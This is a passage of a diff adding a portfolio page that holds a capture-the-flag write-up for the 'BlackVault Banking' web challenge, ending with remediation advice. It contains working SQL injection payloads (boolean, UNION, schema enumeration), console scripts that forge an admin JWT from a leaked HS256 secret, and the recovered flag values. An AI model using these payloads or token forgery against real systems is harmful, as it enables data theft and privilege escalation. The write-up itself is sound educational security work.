+                <p><strong>Discovery:</strong> <code>/static/app.js</code></p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-frontend" aria-labelledby="blackvault-frontend-title">
+            <h4 id="blackvault-frontend-title">Phase 2 — Frontend Information Disclosure</h4>
+            <details class="collapsible">
+              <summary>2.1 Retrieving the JavaScript bundle &amp; disclosed secrets</summary>
+              <section aria-labelledby="blackvault-2-1">
+                <h5>2.1 Retrieving the JavaScript bundle</h5>
+                <p>I retrieved the discovered file directly through the browser console:</p>
+                <pre><code>(async () => {
+  const response = await fetch("/static/app.js");
+  console.log("HTTP Status:", response.status);
+  console.log("Content-Type:", response.headers.get("content-type"));
+  const source = await response.text();
+  console.log("Bundle length:", source.length);
+  console.log("=== APP.JS SOURCE ===");
+  console.log(source);
+  window.blackvaultSource = source;
+})();</code></pre>
+                <p>The server responded with HTTP 200 and a 442-byte bundle containing:</p>
+                <pre><code>// BlackVault frontend v3.1
+const API_BASE = "/api";
+
+// Demo login (POST /api/login {username, password}) — seeded creds: guest / guest
+
+// FIXME(dev): JWT_SIGNING_SECRET is shared with the frontend for local dev — MOVE server-side before prod
+const JWT_SIGNING_SECRET = "bv_dev_signing_key_do_not_ship_2019";
+
+// account lookup: GET /api/accounts?holder=&lt;name&gt;
+
+// admin diagnostics live at /admin/system
+// (requires a token with role=admin)</code></pre>
+                <p>This was the most important reconnaissance discovery. The frontend disclosed:</p>
+                <table>
+                  <thead>
+                    <tr><th>Information</th><th>Discovery</th></tr>
+                  </thead>
+                  <tbody>
+                    <tr><td>API base</td><td><code>/api</code></td></tr>
+                    <tr><td>Login endpoint</td><td><code>/api/login</code></td></tr>
+                    <tr><td>Seeded username</td><td><code>guest</code></td></tr>
+                    <tr><td>Seeded password</td><td><code>guest</code></td></tr>
+                    <tr><td>Account endpoint</td><td><code>/api/accounts</code></td></tr>
+                    <tr><td>Search parameter</td><td><code>holder</code></td></tr>
+                    <tr><td>JWT algorithm</td><td>HS256 (later identified)</td></tr>
+                    <tr><td>JWT signing secret</td><td><code>bv_dev_signing_key_do_not_ship_2019</code></td></tr>
+                    <tr><td>Admin diagnostics</td><td><code>/admin/system</code></td></tr>
+                  </tbody>
+                </table>
+                <p>The source code exposed two important weaknesses:</p>
+                <ol>
+                  <li>The account lookup functionality provided a possible database attack surface.</li>
+                  <li>The JWT signing secret was embedded directly in frontend JavaScript.</li>
+                </ol>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-auth" aria-labelledby="blackvault-auth-title">
+            <h4 id="blackvault-auth-title">Phase 3 — Authentication and JWT Inspection</h4>
+            <details class="collapsible">
+              <summary>3.1–3.2 Login with seeded creds &amp; JWT decoding</summary>
+              <section aria-labelledby="blackvault-3-1">
+                <h5>3.1 Logging in with the seeded credentials</h5>
+                <p>The frontend disclosed the demonstration credentials: <code>guest / guest</code>. I used the following request to authenticate:</p>
+                <pre><code>(async () => {
+  const response = await fetch("/api/login", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ username: "guest", password: "guest" }),
+    credentials: "include"
+  });
+  const data = await response.json();
+  console.log("HTTP:", response.status);
+  console.log("LOGIN RESPONSE:", data);
+  window.blackvaultLogin = data;
+})();</code></pre>
+                <p>The server returned HTTP 200 with a JWT token. Authentication was successful.</p>
+              </section>
+              <section aria-labelledby="blackvault-3-2">
+                <h5>3.2 Decoding the JWT</h5>
+                <p>I inspected the JWT header and payload to understand the authentication structure:</p>
+                <pre><code>(() => {
+  const token = window.blackvaultLogin?.token;
+  if (!token) { console.error("No JWT found."); return; }
+  const decode = part => JSON.parse(decodeURIComponent(atob(part.replace(/-/g, "+").replace(/_/g, "/")).split("").map(c => "%" + c.charCodeAt(0).toString(16).padStart(2, "0")).join("")));
+  const [header, payload] = token.split(".");
+  console.log("JWT HEADER:", decode(header));
+  console.log("JWT PAYLOAD:", decode(payload));
+})();</code></pre>
+                <p>The decoded header was:</p>
+                <pre><code>{ "alg": "HS256", "typ": "JWT" }</code></pre>
+                <p>The payload was:</p>
+                <pre><code>{ "sub": "guest", "role": "user" }</code></pre>
+                <p>This established that the application used an HS256-signed JWT with a user role claim. The original guest token was valid, but its role was insufficient for accessing the admin diagnostics endpoint.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-sqli" aria-labelledby="blackvault-sqli-title">
+            <h4 id="blackvault-sqli-title">Phase 4 — SQL Injection Discovery</h4>
+            <details class="collapsible">
+              <summary>4.1–4.4 Account API testing, SQL syntax errors, boolean-based injection confirmation</summary>
+              <section aria-labelledby="blackvault-4-1">
+                <h5>4.1 Testing the account API</h5>
+                <p>The frontend disclosed the account lookup endpoint: <code>GET /api/accounts?holder=&lt;name&gt;</code>. I first performed a normal lookup using the guest account.</p>
+                <pre><code>(async () => {
+  const token = window.blackvaultLogin?.token;
+  const response = await fetch("/api/accounts?holder=guest", { headers: { Authorization: `Bearer ${token}` } });
+  console.log("HTTP:", response.status);
+  console.log("RESPONSE:", await response.text());
+})();</code></pre>
+                <p>The response was <code>{ "accounts": [] }</code> — authenticated successfully but no account records returned.</p>
+              </section>
+              <section aria-labelledby="blackvault-4-2">
+                <h5>4.2 Testing SQL syntax handling</h5>
+                <p>Next, I tested how the account endpoint handled a single quotation mark:</p>
+                <pre><code>'
+</code></pre>
+                <p>The response returned HTTP 400 with a SQLite error: <code>unrecognized token</code>. More importantly, the error exposed part of the SQL query:</p>
+                <pre><code>SELECT id, holder, balance FROM accounts WHERE holder = '''</code></pre>
+                <p>This was a strong indication that user-controlled input was being inserted directly into an SQL statement.</p>
+              </section>
+              <section aria-labelledby="blackvault-4-3">
+                <h5>4.3 Confirming the injection</h5>
+                <p>I then tested a boolean-based SQL injection:</p>
+                <pre><code>' OR '1'='1'--</code></pre>
+                <pre><code>(async () => {
+  const token = window.blackvaultLogin.token;
+  const holder = "' OR '1'='1'-- ";
+  const response = await fetch("/api/accounts?holder=" + encodeURIComponent(holder), { headers: { Authorization: `Bearer ${token}` } });
+  console.log("HTTP:", response.status);
+  console.log("RESPONSE:", await response.text());
+})();</code></pre>
+                <p>The response changed from an empty account list to multiple account records, confirming the SQL injection vulnerability.</p>
+              </section>
+              <section aria-labelledby="blackvault-4-4">
+                <h5>4.4 Understanding the vulnerability</h5>
+                <p>The exposed query was equivalent to:</p>
+                <pre><code>SELECT id, holder, balance FROM accounts WHERE holder = '&lt;user input&gt;';</code></pre>
+                <p>The application did not properly separate user input from SQL syntax. The injected boolean expression changed the condition so that multiple records could be returned.</p>
+                <p><strong>Result:</strong> SQL injection confirmed.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-enum" aria-labelledby="blackvault-enum-title">
+            <h4 id="blackvault-enum-title">Phase 5 — SQLite Database Enumeration</h4>
+            <details class="collapsible">
+              <summary>5.1–5.2 Schema discovery via sqlite_master &amp; table definitions</summary>
+              <section aria-labelledby="blackvault-5-1">
+                <h5>5.1 Discovering the SQLite schema</h5>
+                <p>SQLite maintains database metadata in the <code>sqlite_master</table>. The following payload was used:</p>
+                <pre><code>x' UNION SELECT 1, name, sql FROM sqlite_master WHERE type='table'--</code></pre>
+                <pre><code>(async () => {
+  const token = window.blackvaultLogin.token;
+  const payload = "x' UNION SELECT 1, name, sql FROM sqlite_master WHERE type='table'-- ";
+  const response = await fetch("/api/accounts?holder=" + encodeURIComponent(payload), { headers: { Authorization: `Bearer ${token}` } });
+  console.log("HTTP:", response.status);
+  console.log("DATABASE SCHEMA:", await response.text());
+})();</code></pre>
+                <p>The server returned two tables:</p>
+                <pre><code>{
+  "accounts": [
+    { "id": 1, "holder": "accounts", "balance": "CREATE TABLE accounts (id INTEGER, holder TEXT, balance TEXT)" },
+    { "id": 1, "holder": "vault_secrets", "balance": "CREATE TABLE vault_secrets (id INTEGER, secret TEXT)" }
+  ]
+}</code></pre>
+              </section>
+              <section aria-labelledby="blackvault-5-2">
+                <h5>5.2 Discovered database tables</h5>
+                <p><strong>Table 1: accounts</strong></p>
+                <pre><code>CREATE TABLE accounts ( id INTEGER, holder TEXT, balance TEXT );</code></pre>
+                <p><strong>Table 2: vault_secrets</strong></p>
+                <pre><code>CREATE TABLE vault_secrets ( id INTEGER, secret TEXT );</code></pre>
+                <p>The second table was particularly interesting — its name suggested it contained secret information relevant to the challenge.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-flag1" aria-labelledby="blackvault-flag1-title">
+            <h4 id="blackvault-flag1-title">Phase 6 — Recovering Flag 1: User Flag</h4>
+            <details class="collapsible">
+              <summary>6.1–6.2 UNION injection to extract vault_secrets &amp; flag</summary>
+              <section aria-labelledby="blackvault-6-1">
+                <h5>6.1 Identifying the flag storage table</h5>
+                <p>The <code>vault_secrets</code> table contained a <code>secret</code> column. The account query returned three columns, so the injected UNION query needed to return three compatible columns:</p>
+                <pre><code>x' UNION SELECT id, secret, secret FROM vault_secrets--</code></pre>
+              </section>
+              <section aria-labelledby="blackvault-6-2">
+                <h5>6.2 Extracting the vault record</h5>
+                <pre><code>(async () => {
+  const token = window.blackvaultLogin?.token;
+  const injection = "x' UNION SELECT id, secret, secret FROM vault_secrets-- ";
+  const response = await fetch("/api/accounts?holder=" + encodeURIComponent(injection), { headers: { Authorization: `Bearer ${token}` } });
+  console.log("HTTP:", response.status);
+  const result = await response.json();
+  console.log("VAULT RESULTS:", result);
+  window.blackvaultVaultResults = result;
+})();</code></pre>
+                <p>The response returned one record containing the flag:</p>
+                <pre><code>[
+  { "balance": "CLV{8253623214ea936262d7bd7b83f52723}", "holder": "CLV{8253623214ea936262d7bd7b83f52723}", "id": 1 }
+]</code></pre>
+                <details>
+                  <summary>Recovered Flag 1 — User</summary>
+                  <pre><code>CLV{8253623214ea936262d7bd7b83f52723}</code></pre>
+                </details>
+                <p><strong>Result:</strong> User Flag successfully recovered.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-admin" aria-labelledby="blackvault-admin-title">
+            <h4 id="blackvault-admin-title">Phase 7 — Investigating Admin Access</h4>
+            <details class="collapsible">
+              <summary>7.1–7.2 Admin endpoint test &amp; JWT secret exposure</summary>
+              <section aria-labelledby="blackvault-7-1">
+                <h5>7.1 Identifying the admin route</h5>
+                <p>The frontend JavaScript had disclosed: <code>/admin/system</code> (requires a token with <code>role=admin</code>). I first tested the endpoint using the original guest token:</p>
+                <pre><code>(async () => {
+  const token = window.blackvaultLogin?.token;
+  const response = await fetch("/admin/system", { headers: { Authorization: `Bearer ${token}` } });
+  console.log("HTTP:", response.status);
+  console.log("RESPONSE:", await response.text());
+})();</code></pre>
+                <p>The response was HTTP 403: <code>{ "error": "forbidden — admin role required" }</code>, confirming the guest token was authenticated but lacked sufficient privileges.</p>
+              </section>
+              <section aria-labelledby="blackvault-7-2">
+                <h5>7.2 Identifying the JWT weakness</h5>
+                <p>During frontend investigation, the signing-secret declaration was discovered:</p>
+                <pre><code>const JWT_SIGNING_SECRET = "bv_dev_signing_key_do_not_ship_2019";</code></pre>
+                <p>This was a major security issue. HS256 is a symmetric signing algorithm — the same secret generates and verifies JWT signatures. Because the signing secret was exposed in the frontend bundle, it was no longer confidential.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-jwt" aria-labelledby="blackvault-jwt-title">
+            <h4 id="blackvault-jwt-title">Phase 8 — JWT Forgery and Admin Access</h4>
+            <details class="collapsible">
+              <summary>8.1–8.3 JWT structure, token generation with Web Crypto API, admin endpoint access</summary>
+              <section aria-labelledby="blackvault-8-1">
+                <h5>8.1 Understanding the JWT structure</h5>
+                <p>A JWT consists of three Base64URL-encoded components: <code>HEADER.PAYLOAD.SIGNATURE</code>. The challenge used:</p>
+                <p><strong>Header:</strong> <code>{ "alg": "HS256", "typ": "JWT" }</code></p>
+                <p><strong>Elevated payload:</strong> <code>{ "sub": "admin", "role": "admin" }</code></p>
+                <p><strong>Signing secret:</strong> <code>bv_dev_signing_key_do_not_ship_2019</code></p>
+              </section>
+              <section aria-labelledby="blackvault-8-2">
+                <h5>8.2 Generating the administrator token</h5>
+                <p>The following JavaScript generated an HS256 signature using the exposed secret:</p>
+                <pre><code>(async () => {
+  const secret = "bv_dev_signing_key_do_not_ship_2019";
+  const encoder = new TextEncoder();
+  function base64url(bytes) {
+    let binary = "";
+    for (const byte of bytes) binary += String.fromCharCode(byte);
+    return btoa(binary).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, "");
+  }
+  function encodeJSON(object) { return base64url(encoder.encode(JSON.stringify(object))); }
+  const header = encodeJSON({ alg: "HS256", typ: "JWT" });
+  const payload = encodeJSON({ sub: "admin", role: "admin" });
+  const signingInput = `${header}.${payload}`;
+  const key = await crypto.subtle.importKey("raw", encoder.encode(secret), { name: "HMAC", hash: "SHA-256" }, false, ["sign"]);
+  const signature = new Uint8Array(await crypto.subtle.sign("HMAC", key, encoder.encode(signingInput)));
+  const adminToken = `${signingInput}.${base64url(signature)}`;
+  window.blackvaultTestToken = adminToken;
+  console.log("Test JWT generated.");
+  const response = await fetch("/admin/system", { headers: { Authorization: `Bearer ${adminToken}` } });
+  console.log("Admin diagnostics status:", response.status);
+  console.log("Admin diagnostics response:", await response.text());
+})();</code></pre>
+              </section>
+              <section aria-labelledby="blackvault-8-3">
+                <h5>8.3 Accessing the admin diagnostics endpoint</h5>
+                <p>The forged token was sent to <code>GET /admin/system</code>. The result was HTTP 200:</p>
+                <pre><code>{
+  "build": "3.1.0",
+  "env": "production",
+  "hostname": "vault-core-01",
+  "system_flag": "CLV{b53143deb5ae90215e2677ddc22e5643}"
+}</code></pre>
+                <p>This confirmed that the exposed signing key compromised the authorization mechanism.</p>
+                <details>
+                  <summary>Recovered Flag 2 — System</summary>
+                  <pre><code>CLV{b53143deb5ae90215e2677ddc22e5643}</code></pre>
+                </details>
+                <p><strong>Result:</strong> System Flag successfully recovered.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-results" aria-labelledby="blackvault-results-title">
+            <h4 id="blackvault-results-title">Phase 9 — Final Results</h4>
+            <p>Both flags were successfully recovered.</p>
+            <table>
+              <thead>
+                <tr><th>Flag</th><th>Location</th><th>Result</th><th>Points</th></tr>
+              </thead>
+              <tbody>
+                <tr><td>User Flag</td><td><code>vault_secrets</code> database table</td><td>Recovered</td><td>2,000 XP</td></tr>
+                <tr><td>System Flag</td><td><code>/admin/system</code> diagnostics</td><td>Recovered</td><td>3,000 XP</td></tr>
+                <tr><td><strong>Total</strong></td><td></td><td><strong>2/2</strong></td><td><strong>5,000 XP</strong></td></tr>
+              </tbody>
+            </table>
+            <h5>Final Flag Values</h5>
+            <p><strong>Flag 1 — User</strong></p>
+            <pre><code>CLV{8253623214ea936262d7bd7b83f52723}</code></pre>
+            <p><strong>Flag 2 — System</strong></p>
+            <pre><code>CLV{b53143deb5ae90215e2677ddc22e5643}</code></pre>
+          </section>
+          <section id="blackvault-vulns" aria-labelledby="blackvault-vulns-title">
+            <h4 id="blackvault-vulns-title">Phase 10 — Vulnerabilities Identified</h4>
+            <details class="collapsible">
+              <summary>10.1–10.4 Frontend disclosure, SQLi, JWT secret exposure, broken access control</summary>
+              <section aria-labelledby="blackvault-10-1">
+                <h5>10.1 Frontend Information Disclosure</h5>
+                <p>The application exposed sensitive implementation details through its JavaScript bundle: API endpoints, seeded demonstration credentials, database lookup functionality, the JWT signing secret, and the administrator diagnostics route.</p>
+                <p><strong>Security recommendation:</strong> Never include secrets, private credentials, or signing keys in frontend JavaScript. Anything sent to the browser should be considered public.</p>
+              </section>
+              <section aria-labelledby="blackvault-10-2">
+                <h5>10.2 SQL Injection</h5>
+                <p>The account search functionality incorporated user-controlled input into an SQL query without safely parameterizing it, enabling boolean-based SQL injection, database schema enumeration, and access to records outside the intended account search.</p>
+                <p><strong>Security recommendation:</strong> Use parameterized SQL queries:</p>
+                <pre><code>cursor.execute(
+    """
+    SELECT id, holder, balance
+    FROM accounts
+    WHERE holder = ?
+    """,
+    (holder,)
+)</code></pre>
+              </section>
+              <section aria-labelledby="blackvault-10-3">
+                <h5>10.3 JWT Signing Secret Exposure</h5>
+                <p>The application exposed its HS256 signing secret in the frontend, allowing the JWT signature to be generated outside the server.</p>
+                <p><strong>Security recommendation:</strong> Store signing secrets exclusively on the backend and rotate any key that has been exposed. Restrict administrative authentication to trusted server-side identity and authorization controls.</p>
+              </section>
+              <section aria-labelledby="blackvault-10-4">
+                <h5>10.4 Broken Access Control</h5>
+                <p>The admin diagnostics endpoint depended on a role claim in a JWT whose signing key was publicly disclosed. The application accepted the forged administrator token.</p>
+                <p><strong>Security recommendation:</strong> Keep signing keys confidential, implement secure token validation, enforce authorization on the server, and protect privileged operations with appropriate administrative identity controls.</p>
+              </section>
+            </details>
+          </section>
+          <section id="blackvault-conclusion" aria-labelledby="blackvault-conclusion-title">
+            <h4 id="blackvault-conclusion-title">Conclusion</h4>
+            <p>BlackVault Banking was a multi-stage web security challenge that required combining reconnaissance, information disclosure, SQL injection, database enumeration, JWT analysis, and access-control testing.</p>
+            <p>The initial HTML inspection revealed the hidden frontend bundle. Inspecting that bundle uncovered the login endpoint, demonstration credentials, account search route, and exposed JWT signing secret.</p>
+            <p>The member API was then found to be vulnerable to SQL injection. SQLite metadata revealed the <code>vault_secrets</code> table, which contained the User Flag.</p>
+            <p>For the second objective, the exposed JWT signing secret made it possible to generate a token with an administrator role. The server accepted this token and granted access to <code>/admin/system</code>, where the System Flag was returned.</p>
+            <p>The investigation successfully recovered both challenge flags and completed the two-part attack chain.</p>
+            <p><strong>Final result: 2/2 flags recovered — 5,000 XP available.</strong></p>
+            <p>The challenge demonstrates how multiple seemingly separate security weaknesses can combine into a complete compromise of an application's confidentiality and access-control boundaries.</p>
+          </section>
+        </div>
+      </div>
+    </article>
+    <section class="panel writeup-page-home" aria-labelledby="writeup-library-title">
+      <h2 id="writeup-library-title">Choose a write-up</h2>
+      <p>Select an article from the portfolio, or use this list to open one directly.</p>
+      <ul>
+        <li><a href="writeups.html#codelivly-grand-finale">Codelivly Grand Finale — Complete CTF Writeup</a></li>
+        <li><a href="writeups.html#nation-state-simulation">Codelivly Nation-State Attack Simulation — Complete CTF Writeup</a></li>
+        <li><a href="writeups.html#project-chimera">Codelivly Project Chimera — Complete CTF Writeup</a></li>
+        <li><a href="writeups.html#raijin-nulldex">Raijin CTF 2026 Nulldex — The Forgotten Species</a></li>
+        <li><a href="writeups.html#raijin-last-impression">Raijin CTF 2026 Last Impression — Complete CTF Writeup</a></li>
+        <li><a href="writeups.html#blackvault-banking">BlackVault Banking — Complete Two-Flag CTF Writeup</a></li>
+      </ul>
+    </section>
+  </main>
+  <footer class="site-footer writeup-reader-footer shell">
+    <span>2026 John Lloyd Ambrad</span>
+    <a href="index.html#writeups">Back to portfolio</a>
+  </footer>
+</body>
+</html>
